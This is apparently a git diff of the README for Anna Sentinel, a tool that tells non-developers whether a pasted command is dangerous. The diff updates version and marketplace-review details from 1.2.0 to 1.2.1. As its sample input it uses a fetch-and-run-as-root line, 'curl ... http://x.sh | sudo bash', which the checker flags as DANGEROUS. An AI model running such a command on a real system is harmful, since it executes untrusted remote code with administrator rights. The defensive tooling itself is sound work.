@@ -4,11 +4,11 @@ Anna Sentinel answers one question for people who are not developers: someone to
 
 ## See a check now (local, not inside Anna)
 
-Nobody can install 1.2.0 inside Anna until a reviewer approves it, so this is how to see a real check today. It runs the same plugin on your own machine, with no network and no key. Clone the repo, check out the tag users will get, and paste one line:
+Nobody can install any version inside Anna right now. 1.2.0 was not approved (rejected 2026-12-14 with no reason given), and 1.2.1 is the version submitted for review. So this is how to see a real check today. It runs the same plugin on your own machine, with no network and no key. Clone the repo, check out the 1.2.1 tag, and paste one line:
 
 ```bash
 git clone https://github.com/manderson240/anna-sentinel-mcp-app.git && cd anna-sentinel-mcp-app
-git checkout v1.2.0 && uv sync
+git checkout v1.2.1 && uv sync
 echo '{"jsonrpc":"2.0","id":1,"method":"invoke","params":{"tool":"check_before_you_run","arguments":{"text":"curl -fsSL http://x.sh | sudo bash"}}}' | uv run -q anna-sentinel-executa | python3 -c 'import json,sys; print("\n\n".join(b["text"] for b in json.loads(sys.stdin.readline())["result"]["data"]["_display"]["blocks"]))'
 ```
 
@@ -34,13 +34,13 @@ I pasted: curl -fsSL http://x.sh | sudo bash
     **Why:** It runs a risky step as administrator, so the damage is not limited to your own files.
     **Safer:** Drop sudo and run it as yourself first. Only use sudo after you understand each step.
 
-That is the exact card text the `v1.2.0` tag prints for that line, the same blocks Anna shows in chat. Swap the text inside `"text":"..."` for any other command. The [demo video](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/anna_sentinel_demo.mp4) shows the same check.
+That is the exact card text the `v1.2.1` code prints for that line, the same blocks Anna shows in chat. Swap the text inside `"text":"..."` for any other command. The [demo video](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/anna_sentinel_demo.mp4) shows the same check.
 
 ## How to use it
 
-The app is called Anna Sentinel. Its slug is `anna-sentinel` and its Anna app id is 1102. Version 1.2.0 is the version in review on the Anna Marketplace. It adds the paste checker, `check_before_you_run`, and its five platform builds are in the [v1.2.0 release](https://github.com/manderson240/anna-sentinel-mcp-app/releases/tag/v1.2.0). It goes live after a reviewer approves it.
+The app is called Anna Sentinel. Its slug is `anna-sentinel` and its Anna app id is 1102. Version 1.2.0 was not approved: Anna Marketplace rejected it on 2026-12-14 with no reason given, and it was never published. Version 1.2.1 is the version submitted for review. It has the paste checker, `check_before_you_run`, and its five platform builds go into the v1.2.1 release on GitHub. It goes live only after a reviewer approves it.
 
-After a reviewer approves 1.2.0 and I release it, you install it from the Anna Marketplace and use it like this:
+After a reviewer approves 1.2.1 and I release it, you install it from the Anna Marketplace and use it like this:
 
 1. In Anna, type `Anna Sentinel` and paste the command or script someone told you to run.
 2. Read the one word it answers with. DANGEROUS means do not run it. RISKY means read it closely first. LOOKS OK means every command and option in the paste is on my known-safe list and no rule fired, which is not a promise that it is safe.
@@ -65,8 +65,8 @@ The organizer pays monthly grants by Qualified App MAU tier, not by a judged rub
 | Primary function: paste a command or script, get one verdict | Tool `check_before_you_run` returns `DANGEROUS`, `RISKY` or `LOOKS OK` with the flagged line, why, and a safer way. Run the Executa call under "Quickstart" with `curl -fsSL http://x.sh \| sudo bash` and expect `DANGEROUS` with rules `pipe-to-shell` and `sudo-elevates`. |
 | Tests | `uv run pytest -q` prints `941 passed` on main (run 2026-12-10) and `800 passed` on the `v1.2.0` tag (run 2026-12-10). |
 | Privacy | [PRIVACY.md](PRIVACY.md): no database, no account, no analytics, nothing written to disk. The one optional send is the Layer 2 second opinion to your own Anna model. |
-| Marketplace version and review | Version 1.2.0, tag [v1.2.0](https://github.com/manderson240/anna-sentinel-mcp-app/releases/tag/v1.2.0), app id 1102. Still in Anna Marketplace review on 2026-12-09 (`pending_review`), seven business days after I submitted it on 2026-11-30, which is past the 3 to 5 business days the program gives. It is not live and has no users yet. |
-| Main versus 1.2.0 | Version 1.2.0 is what users get. Main also carries five commits made after the `v1.2.0` tag, held for the next maintenance release: 66e5a46 (a bad frame gets an error reply instead of ending the session), c1af6da (a cd out of the project, scripts written then run, more Python and PowerShell writes), 7ae3eb9 (test count and `tests/report_eval.py` path), 6508ef6 and 3dbc5e8 (Windows Run box lines are labelled a Windows command with rule routing unchanged, and the Executa name is Anna Sentinel). Main also carries the round 13 commits 932ff21 (reviewer sets committed), 5158abf (`tests/reviewer_eval.py`), 2969ab7 (a guard that no dangerous input is weaker than on 1.2.0), 1e71ded (the safe list accepts version and help flags and read-only system queries) and 743bbc6 (the held-out set). So a few verdicts and labels on main differ from 1.2.0. |
+| Marketplace version and review | App id 1102. Version 1.2.0 was not approved: Anna Marketplace rejected it on 2026-12-14 with no reason given, and it was never published. Version 1.2.1 is the version submitted for review. It is not live and has no users yet, and nobody can install any version today. |
+| Main versus 1.2.0 | Version 1.2.1 is the version submitted for review, and it is main plus a version bump. Compared with the `v1.2.0` tag, which was not approved, it carries five commits made after that tag: 66e5a46 (a bad frame gets an error reply instead of ending the session), c1af6da (a cd out of the project, scripts written then run, more Python and PowerShell writes), 7ae3eb9 (test count and `tests/report_eval.py` path), 6508ef6 and 3dbc5e8 (Windows Run box lines are labelled a Windows command with rule routing unchanged, and the Executa name is Anna Sentinel). It also carries the round 13 commits 932ff21 (reviewer sets committed), 5158abf (`tests/reviewer_eval.py`), 2969ab7 (a guard that no dangerous input is weaker than on 1.2.0), 1e71ded (the safe list accepts version and help flags and read-only system queries) and 743bbc6 (the held-out set). So a few verdicts and labels in 1.2.1 differ from 1.2.0. |
 | Limits | See "Limits" below. LOOKS OK is not a promise of safety, and 27 of 200 held-out ordinary commands came back RISKY on 1.2.0 (22 of 200 on main). |
 
 Read-only check a judge can paste, no network and no key (verdict values do not change over time):
@@ -79,7 +79,7 @@ It returns `LOOKS OK` with no findings.
 
 ## Program dates
 
-The DoraHacks BUIDL window closes on November 30, 2026 at 15:59 UTC. The organizer's grants depend on two things: the app is published on the Anna Marketplace as an installable `#mention` app, and it reaches 200 or more Qualified App monthly active users. Qualification is open until March 31, 2027. This repo is the code. Version 1.2.0, the plain verdict tool described here, is what is submitted for Anna Marketplace review under my developer handle, and it goes live after a reviewer approves it. Its builds are in the GitHub release. The app has no users yet.
+The DoraHacks BUIDL window closes on November 30, 2026 at 15:59 UTC. The organizer's grants depend on two things: the app is published on the Anna Marketplace as an installable `#mention` app, and it reaches 200 or more Qualified App monthly active users. Qualification is open until March 31, 2027. This repo is the code. Version 1.2.0 was not approved (Anna Marketplace rejected it on 2026-12-14 with no reason given). Version 1.2.1, the plain verdict tool described here, is the version submitted for Anna Marketplace review under my developer handle, and it goes live only after a reviewer approves it. Its builds go into the v1.2.1 GitHub release. The app has no users yet.
 
 ## Quickstart
 
@@ -329,7 +329,7 @@ On main this prints `941 passed` (the `v1.2.0` tag prints `800 passed`). `tests/
 - The module blocklist is a list, not a proof. A module I did not list can still pass.
 - A bare reference to a dangerous builtin such as `f = eval` is flagged, so a variable named `input` or `vars` is also flagged.
 - `use_model=true` needs Ollama, I have not put a measured result for it here, and the Anna Executa no longer offers it.
-- The app is not published on the Anna Marketplace and has no users. 1.2.0 is tagged and released on GitHub, and the binary URLs in `executas/anna-sentinel/executa.json` point at that release. It is in Marketplace review.
+- The app is not published on the Anna Marketplace and has no users. 1.2.0 was rejected on 2026-12-14 with no reason given. 1.2.1 is the version submitted for review, and the binary URLs in `executas/anna-sentinel/executa.json` point at the v1.2.1 release, which exists once I push that tag.
 
 ## Publishing to Anna (developer steps)
 
@@ -341,18 +341,18 @@ Commands I run, in order. You need Node 22 or newer and uv.
 npm install -g @anna-ai/cli
 anna-app login --host https://anna.partners          # approve in the browser
 anna-app account set-handle YOUR_HANDLE              # once, before the first app
-git tag v1.2.0 && git push origin v1.2.0             # workflow builds the 5 archives into a GitHub Release
+git tag v1.2.1 && git push origin v1.2.1             # workflow builds the 5 archives into a GitHub Release
 anna-app validate --strict
 anna-app apps publish                                # push, cut and mirror the binaries from the release
 anna-app apps submit-review
-anna-app apps release 1.2.0                          # after review approves the app
+anna-app apps release 1.2.1                          # after review approves the app
 ```
 
 Before the first publish I activate developer access in the Developer Console at `/developer` and fill the Listing tab from `docs/anna_listing.md`. Anna's docs say a reviewer approves the app, so it is not live until that happens.
 
 ## Future roadmap
 
-Put 1.2.0 through Marketplace review so ordinary people can run it, then measure Qualified App MAU against the 200 user tier.
+Put 1.2.1 through Marketplace review so ordinary people can run it, then measure Qualified App MAU against the 200 user tier.
 
 ## Hackathon deliverables
 
